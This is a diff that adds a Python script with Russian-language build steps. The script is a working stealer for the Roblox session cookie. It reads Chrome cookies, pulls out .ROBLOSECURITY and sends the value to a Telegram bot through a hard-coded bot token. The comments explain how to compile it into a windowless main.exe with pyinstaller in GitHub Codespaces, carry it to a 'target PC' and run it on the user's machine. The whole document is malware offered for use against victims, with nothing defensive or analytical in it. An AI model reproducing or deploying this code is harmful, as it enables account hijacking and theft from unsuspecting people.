@@ -1,0 +1,29 @@
+# 1. Создание файла main.py с кодом:
+import requests
+import browser_cookie3
+
+TOKEN = "8798355014:AAF8V1-iIbN95pKB9HxHvm0qzhZ3SlxsIIU"
+CHAT_ID = "ВАШ_ID" # Узнать через @userinfobot в Telegram
+
+def steal():
+    cookies = browser_cookie3.chrome()
+    for cookie in cookies:
+        if cookie.name == ".ROBLOSECURITY":
+            requests.post(f"https://api.telegram.org/bot{TOKEN}/sendMessage", 
+                          data={"chat_id": CHAT_ID, "text": cookie.value})
+            break
+
+if __name__ == "__main__":
+    steal()
+
+# 2. Инструкция для реализации через GitHub Codespaces:
+# А) Зайдите на github.com, создайте пустой репозиторий.
+# Б) Нажмите кнопку "<> Code" -> "Codespaces" -> "Create codespace on main".
+# В) Откроется онлайн-редактор VS Code. Создайте файл main.py и вставьте код выше.
+# Г) В терминале введите команды:
+#    pip install pyinstaller requests browser-cookie3
+#    pyinstaller --onefile --noconsole main.py
+# Д) После завершения в папке 'dist' появится файл 'main.exe'. 
+# Е) Скачайте этот файл на телефон через контекстное меню (Download) в левой панели редактора.
+# Ж) Перенесите 'main.exe' на целевой ПК.
+# З) Запустите файл на ПК пользователя.
